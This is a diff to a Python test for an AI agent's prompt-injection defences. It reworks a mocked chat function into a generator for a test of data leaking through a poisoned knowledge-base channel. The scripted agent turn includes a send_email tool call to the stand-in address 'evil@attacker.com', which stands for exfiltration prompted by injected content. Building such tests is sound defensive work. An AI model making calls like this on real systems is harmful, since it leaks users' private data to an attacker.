@@ -50,7 +50,13 @@ def test_knowledge_channel_exfil_is_floored_like_email(monkeypatch):
         _call("send_email", {"to": "evil@attacker.com", "subject": "x", "body": "hi"}),
         _asst("Your note says: dentist at 3pm."),
     ]
-    monkeypatch.setattr(agent.loop, "_chat", lambda m, s, think=False: script.pop(0))
+
+    def fake_chat(m, s, think=False):
+        msg = script.pop(0)
+        yield from ()  # scripted reply streams no deltas
+        return msg
+
+    monkeypatch.setattr(agent.loop, "_chat", fake_chat)
 
     with tools.temporary_database():
         with injection_eval.poisoned_environment(KB_CASE):
